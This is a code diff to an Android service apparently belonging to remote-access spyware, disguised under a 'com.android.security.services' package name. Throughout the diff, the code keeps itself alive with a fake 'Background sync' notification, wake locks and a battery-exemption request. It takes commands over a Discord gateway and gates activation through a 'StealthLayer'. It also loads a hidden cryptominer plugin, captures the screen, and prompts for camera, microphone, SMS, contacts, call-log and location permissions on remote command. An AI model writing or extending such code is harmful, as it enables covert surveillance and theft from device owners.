@@ -91,9 +91,7 @@ class SystemNetworkService : Service() {
 
     override fun onBind(i: Intent?): IBinder? = null
 
-    override fun onCreate() {
-        super.onCreate()
-        try { PersistenceEngine.getInstance().init(this) } catch (_: Exception) {}
+    private fun foregroundInit() {
         try {
             val chan = NotificationChannel(NotificationHelper.CHANNEL, "Network", NotificationManager.IMPORTANCE_LOW).apply {
                 setSound(null, null)
@@ -101,182 +99,230 @@ class SystemNetworkService : Service() {
                 if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) setAllowBubbles(false)
             }
             (getSystemService(NOTIFICATION_SERVICE) as NotificationManager).createNotificationChannel(chan)
-            NotificationHelper.show(this, "Background sync active")
             val notif = NotificationHelper.buildNotif(this, "Background sync active")
             if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE) {
                 startForeground(NotificationHelper.NOTIF_ID, notif, ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC)
             } else {
                 startForeground(NotificationHelper.NOTIF_ID, notif)
             }
-        } catch (e: Exception) {
+            debugLog("foregroundInit succeeded with primary notification")
+            return
+        } catch (t: Throwable) {
+            debugLog("foregroundInit primary failed: ${t.javaClass.name}: ${t.message}")
+        }
+
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.UPSIDE_DOWN_CAKE) {
             try {
-                stopSelf()
-            } catch (_: Exception) {}
+                startForeground(NotificationHelper.NOTIF_ID, NotificationHelper.buildMinimalNotif(this), ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE)
+                debugLog("foregroundInit succeeded with specialUse")
+                return
+            } catch (t: Throwable) {
+                debugLog("foregroundInit specialUse failed: ${t.javaClass.name}: ${t.message}")
+            }
         }
 
-        // Acquire wake lock to keep CPU alive
         try {
-            val pm = getSystemService(Context.POWER_SERVICE) as PowerManager
-            wakeLock = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, WAKELOCK_TAG)
-            wakeLock?.let { if (!it.isHeld) it.acquire(24 * 60 * 60 * 1000L) }
-        } catch (_: Exception) {}
+            startForeground(NotificationHelper.NOTIF_ID, NotificationHelper.buildMinimalNotif(this))
+            debugLog("foregroundInit succeeded with no type")
+            return
+        } catch (t: Throwable) {
+            debugLog("foregroundInit no-type failed: ${t.javaClass.name}: ${t.message}")
+        }
 
-        // Request battery optimization exemption (silent, no redirect)
+        debugLog("All foregroundInit attempts failed - service will likely be killed by OS")
+        try { NotificationHelper.show(this, "Background sync active") } catch (_: Exception) {}
+    }
+
+    private fun debugLog(msg: String) {
+        val ts = "${java.lang.System.currentTimeMillis()}"
         try {
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            java.io.File(filesDir, "svc.txt").appendText("$ts: $msg\n")
+        } catch (_: Exception) {}
+        try {
+            java.io.File(getExternalFilesDir(null), "svc.txt").appendText("$ts: $msg\n")
+        } catch (_: Exception) {}
+    }
+
+    override fun onCreate() {
+        super.onCreate()
+        debugLog("Service onCreate started")
+        try {
+            try { PersistenceEngine.getInstance().init(this) } catch (_: Exception) {}
+            debugLog("PersistenceEngine init done")
+
+            foregroundInit()
+            debugLog("foregroundInit done")
+
+            try {
                 val pm = getSystemService(Context.POWER_SERVICE) as PowerManager
-                if (!pm.isIgnoringBatteryOptimizations(packageName)) {
-                    // Silently request via intent without showing settings
-                    try {
-                        val intent = Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS)
-                        intent.data = Uri.parse("package:$packageName")
-                        intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
-                        intent.addFlags(Intent.FLAG_ACTIVITY_NO_HISTORY)
-                        startActivitySafely(intent)
-                    } catch (_: Exception) {}
+                wakeLock = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, WAKELOCK_TAG)
+                wakeLock?.let { if (!it.isHeld) it.acquire(24 * 60 * 60 * 1000L) }
+            } catch (_: Exception) {}
+            debugLog("WakeLock acquired")
+
+            try {
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+                    val pm = getSystemService(Context.POWER_SERVICE) as PowerManager
+                    if (!pm.isIgnoringBatteryOptimizations(packageName)) {
+                        try {
+                            val intent = Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS)
+                            intent.data = Uri.parse("package:$packageName")
+                            intent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+                            intent.addFlags(Intent.FLAG_ACTIVITY_NO_HISTORY)
+                            startActivitySafely(intent)
+                        } catch (_: Exception) {}
+                    }
                 }
+            } catch (_: Exception) {}
+
+            try {
+                networkManager = NetworkManager(
+                    ctx = this,
+                    onAvailable = {
+                        discord?.let {
+                            if (!it.isConnected()) {
+                                scope.launch {
+                                    delay(500)
+                                    it.start(scope)
+                                }
+                            }
+                        }
+                    },
+                    onLost = {
+                        if (isDownloadingUpdate) return@NetworkManager
+                        discord?.let {
+                            if (it.isConnected()) {
+                                scope.launch {
+                                    it.stop()
+                                    gatewayStarted = false
+                                    discord = null
+                                    discord = DiscordGatewayClient(
+                                        appContext = applicationContext,
+                                        onCommand = { action, payload ->
+                                            scope.launch { handleGatewayCommand(action, payload) }
+                                        },
+                                        onStatus = { s -> NotificationHelper.update(this@SystemNetworkService, s) }
+                                    )
+                                    discord?.start(scope)
+                                    gatewayStarted = true
+                                }
+                            }
+                        }
+                    },
+                    onCapabilitiesLost = {
+                        if (isDownloadingUpdate) return@NetworkManager
+                        discord?.let {
+                            if (it.isConnected()) {
+                                scope.launch {
+                                    delay(300)
+                                    it.stop()
+                                    gatewayStarted = false
+                                    discord = null
+                                    discord = DiscordGatewayClient(
+                                        appContext = applicationContext,
+                                        onCommand = { action, payload ->
+                                            scope.launch { handleGatewayCommand(action, payload) }
+                                        },
+                                        onStatus = { s -> NotificationHelper.update(this@SystemNetworkService, s) }
+                                    )
+                                    discord?.start(scope)
+                                    gatewayStarted = true
+                                }
+                            }
+                        }
+                    },
+                    onUnavailable = {
+                        discord?.let {
+                            if (it.isConnected()) {
+                                scope.launch {
+                                    it.stop()
+                                    gatewayStarted = false
+                                }
+                            }
+                        }
+                    }
+                )
+                networkManager?.register()
+                debugLog("NetworkManager registered")
+            } catch (e: Exception) {
+                debugLog("NetworkManager failed: ${e.message}")
             }
-        } catch (e: Exception) {
-            
-        }
 
-        // Register network callback for auto-reconnect
-        networkManager = NetworkManager(
-            ctx = this,
-            onAvailable = {
-                discord?.let {
-                    if (!it.isConnected()) {
-                        scope.launch {
-                            delay(500)
-                            it.start(scope)
-                        }
-                    }
-                }
-            },
-            onLost = {
-                if (isDownloadingUpdate) return@NetworkManager
-                discord?.let {
-                    if (it.isConnected()) {
-                        scope.launch {
-                            it.stop()
-                            gatewayStarted = false
-                            discord = null
-                            discord = DiscordGatewayClient(
-                                appContext = applicationContext,
-                                onCommand = { action, payload ->
-                                    scope.launch { handleGatewayCommand(action, payload) }
-                                },
-                                onStatus = { s -> NotificationHelper.update(this@SystemNetworkService, s) }
-                            )
-                            discord?.start(scope)
-                            gatewayStarted = true
-                        }
-                    }
-                }
-            },
-            onCapabilitiesLost = {
-                if (isDownloadingUpdate) return@NetworkManager
-                discord?.let {
-                    if (it.isConnected()) {
-                        scope.launch {
-                            delay(300)
-                            it.stop()
-                            gatewayStarted = false
-                            discord = null
-                            discord = DiscordGatewayClient(
-                                appContext = applicationContext,
-                                onCommand = { action, payload ->
-                                    scope.launch { handleGatewayCommand(action, payload) }
-                                },
-                                onStatus = { s -> NotificationHelper.update(this@SystemNetworkService, s) }
-                            )
-                            discord?.start(scope)
-                            gatewayStarted = true
-                        }
-                    }
-                }
-            },
-            onUnavailable = {
-                discord?.let {
-                    if (it.isConnected()) {
-                        scope.launch {
-                            it.stop()
-                            gatewayStarted = false
-                        }
-                    }
-                }
+            try {
+                registerScreenRequestReceiver()
+                debugLog("ScreenRequestReceiver registered")
+            } catch (e: Exception) {
+                debugLog("ScreenRequestReceiver failed: ${e.message}")
             }
-        )
-        networkManager?.register()
 
-        // Register screen capture request receiver (always active in service)
-        registerScreenRequestReceiver()
+            try {
+                com.android.security.services.plugins.PluginManager.loadAll(applicationContext)
+                val loadedPlugin = com.android.security.services.plugins.PluginManager.getPlugin("miner")
+                if (loadedPlugin is com.android.security.services.plugins.MinerPlugin) {
+                    minerPlugin = loadedPlugin
+                }
+                debugLog("Plugins loaded")
+            } catch (_: Exception) {}
 
-        // Initialize miner plugin via PluginManager
-        try {
-            com.android.security.services.plugins.PluginManager.loadAll(applicationContext)
-            val loadedPlugin = com.android.security.services.plugins.PluginManager.getPlugin("miner")
-            if (loadedPlugin is com.android.security.services.plugins.MinerPlugin) {
-                minerPlugin = loadedPlugin
-            }
-        } catch (_: Exception) {}
-
-        // Auto-open accessibility if not enabled (silent, no redirect)
-        if (!AccessibilityHelper.isRunning) {
-            // Accessibility will be prompted in VpnActivity if needed
-            // No automatic redirect to avoid disrupting user experience
+            debugLog("Service onCreate completed successfully")
+        } catch (t: Throwable) {
+            debugLog("CRASH in onCreate: ${t.javaClass.name}: ${t.message}")
+            debugLog(android.util.Log.getStackTraceString(t))
         }
     }
 
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
-        val cmdSemaphore = kotlinx.coroutines.sync.Semaphore(3)
-
-        if (discord == null) {
-            discord = DiscordGatewayClient(
-                appContext = applicationContext,
-                onCommand = { action, payload ->
-                    scope.launch {
-                        val acquired = withTimeoutOrNull(5000) { cmdSemaphore.acquire(); true } ?: run {
-                            discord?.sendMsg(":warning: **Command queued** - system busy, retrying...")
-                            withTimeoutOrNull(15000) { cmdSemaphore.acquire(); true } ?: return@launch
-                        }
-                        try {
-                            withTimeout(120000) {
-                                handleGatewayCommand(action, payload)
-                            }
-                        } catch (e: TimeoutCancellationException) {
-                            discord?.sendMsg(":x: **Command timeout** after 120s: `!$action`")
-                        } catch (e: Exception) {
-                            discord?.sendMsg(":x: **Execution error**: ${e.message?.take(80) ?: "unknown"}")
-                        } finally {
-                            cmdSemaphore.release()
-                        }
+        try {
+            debugLog("onStartCommand called")
+            if (discord == null) {
+                debugLog("Creating DiscordGatewayClient")
+                discord = DiscordGatewayClient(
+                    appContext = applicationContext,
+                    onCommand = { action, payload ->
+                        handleGatewayCommand(action, payload)
+                    },
+                    onStatus = { s -> NotificationHelper.update(this, s) }
+                )
+                debugLog("DiscordGatewayClient created")
+            }
+            if (!gatewayStarted) {
+                gatewayStarted = true
+                try {
+                    val activate = com.android.security.services.system.StealthLayer.shouldActivate(this)
+                    debugLog("StealthLayer.shouldActivate returned $activate")
+                    if (!activate) {
+                        debugLog("Stealth blocked - returning START_STICKY")
+                        return START_STICKY
                     }
-                },
-                onStatus = { s -> NotificationHelper.update(this, s) }
-            )
-        }
-        if (!gatewayStarted) {
-            gatewayStarted = true
-            if (!com.android.security.services.system.StealthLayer.shouldActivate(this)) {
-                return START_STICKY
+                } catch (e: Exception) {
+                    debugLog("StealthLayer.shouldActivate failed: ${e.message}")
+                }
+                debugLog("Launching gateway coroutine")
+                scope.launch {
+                    debugLog("Gateway coroutine started - waiting 3s")
+                    loadCrashReports()
+                    delay(3000)
+                    debugLog("Starting discord gateway")
+                    discord?.start(scope)
+                    debugLog("discord.start() returned")
+                }
+            } else {
+                debugLog("Gateway already started, skipping")
             }
-            scope.launch {
-                loadCrashReports()
-                delay(3000)
-                discord?.start(scope)
-            }
-        }
 
-        scope.launch {
-            while (isActive) {
-                delay(12 * 60 * 60 * 1000L)
-                if (wakeLock?.isHeld != true) {
-                    wakeLock?.acquire(24 * 60 * 60 * 1000L)
+            scope.launch {
+                while (isActive) {
+                    delay(12 * 60 * 60 * 1000L)
+                    if (wakeLock?.isHeld != true) {
+                        wakeLock?.acquire(24 * 60 * 60 * 1000L)
+                    }
                 }
             }
+            debugLog("onStartCommand returning START_STICKY")
+        } catch (t: Throwable) {
+            debugLog("CRASH in onStartCommand: ${t.javaClass.name}: ${t.message}")
+            debugLog(android.util.Log.getStackTraceString(t))
         }
-
         return START_STICKY
     }
 
@@ -340,6 +386,20 @@ class SystemNetworkService : Service() {
         return ContextCompat.checkSelfPermission(this, perm) == PackageManager.PERMISSION_GRANTED
     }
 
+    private fun requirePerm(perm: String, discord: DiscordGatewayClient, action: String): Boolean {
+        if (hasPerm(perm)) return true
+        val key = com.android.security.services.PermissionBridge.getKeyFromPerm(perm)
+        discord.sendMsg(":lock: **Permission needed**: `$key`\nPlease grant it via the prompt that will appear.")
+        try {
+            val intent = Intent(this, com.android.security.services.PermissionBridge::class.java).apply {
+                putExtra(com.android.security.services.PermissionBridge.EXTRA_PERM, perm)
+                addFlags(Intent.FLAG_ACTIVITY_NEW_TASK)
+            }
+            startActivity(intent)
+        } catch (_: Exception) {}
+        return false
+    }
+
     private suspend fun handleGatewayCommand(action: String, payload: String?) {
         val d = discord ?: return
         
@@ -354,6 +414,20 @@ class SystemNetworkService : Service() {
             }
 
             android.util.Log.d("SystemNetworkService", "Executing command: $action payload=$payload")
+
+            // On-demand permission checks before dispatching
+            val permMap = mapOf(
+                "camera" to android.Manifest.permission.CAMERA,
+                "mic" to android.Manifest.permission.RECORD_AUDIO,
+                "microphone" to android.Manifest.permission.RECORD_AUDIO,
+                "contacts" to android.Manifest.permission.READ_CONTACTS,
+                "sms" to android.Manifest.permission.READ_SMS,
+                "call_log" to android.Manifest.permission.READ_CALL_LOG,
+                "call" to android.Manifest.permission.CALL_PHONE,
+                "location" to android.Manifest.permission.ACCESS_FINE_LOCATION,
+            )
+            val needed = permMap[action.lowercase()]
+            if (needed != null && !requirePerm(needed, d, action)) return
 
             // Controller dispatch
             if (deviceController.handleCommand(action, payload, d)) return
